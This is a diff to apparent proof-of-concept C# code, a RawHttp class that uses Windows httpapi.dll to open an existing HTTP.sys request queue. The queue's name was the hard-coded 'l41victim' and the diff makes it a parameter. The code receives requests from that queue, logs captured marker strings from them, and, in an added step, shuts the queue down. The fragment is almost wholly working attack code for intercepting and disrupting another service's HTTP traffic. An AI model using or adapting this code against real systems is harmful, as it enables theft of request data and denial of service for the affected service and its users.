@@ -17,14 +17,16 @@ internal static class RawHttp
 
     [DllImport("httpapi.dll", ExactSpelling = true)]
     private static extern uint HttpReceiveHttpRequest(IntPtr queueHandle, uint requestId, uint flags, byte[] buffer, uint bufferLength, out uint bytesReturned, IntPtr overlapped);
+    [DllImport("httpapi.dll", ExactSpelling = true)]
+    private static extern uint HttpShutdownRequestQueue(IntPtr queueHandle);
 
-    internal static void Run(Action<string> log)
+    internal static void Run(Action<string> log, string queueName)
     {
         log($"WHOAMI={Environment.UserName} mode=raw");
         var ver = new HTTPAPI_VERSION { Major = 2, Minor = 0 };
         var init = HttpInitialize(ver, HTTP_INITIALIZE_SERVER, IntPtr.Zero);
         log($"HTTP_INITIALIZE rc={init} err={Marshal.GetLastWin32Error()}");
-        var rcCreate = HttpCreateRequestQueue(ver, "l41victim", IntPtr.Zero, OPEN_EXISTING, out var queue);
+        var rcCreate = HttpCreateRequestQueue(ver, queueName, IntPtr.Zero, OPEN_EXISTING, out var queue);
         var err = Marshal.GetLastWin32Error();
         log($"HTTP_CREATE rc={rcCreate} err={err} handle={queue}");
         if (rcCreate != 0 || queue == IntPtr.Zero)
@@ -50,6 +52,8 @@ internal static class RawHttp
                         log($"CAPTURED_MARKER {marker} :: {seg}");
                     }
                 }
+                var sd = HttpShutdownRequestQueue(queue);
+                log($"QUEUE_SHUTDOWN rc={sd} err={Marshal.GetLastWin32Error()}");
                 log("RAW_DONE");
                 return;
             }
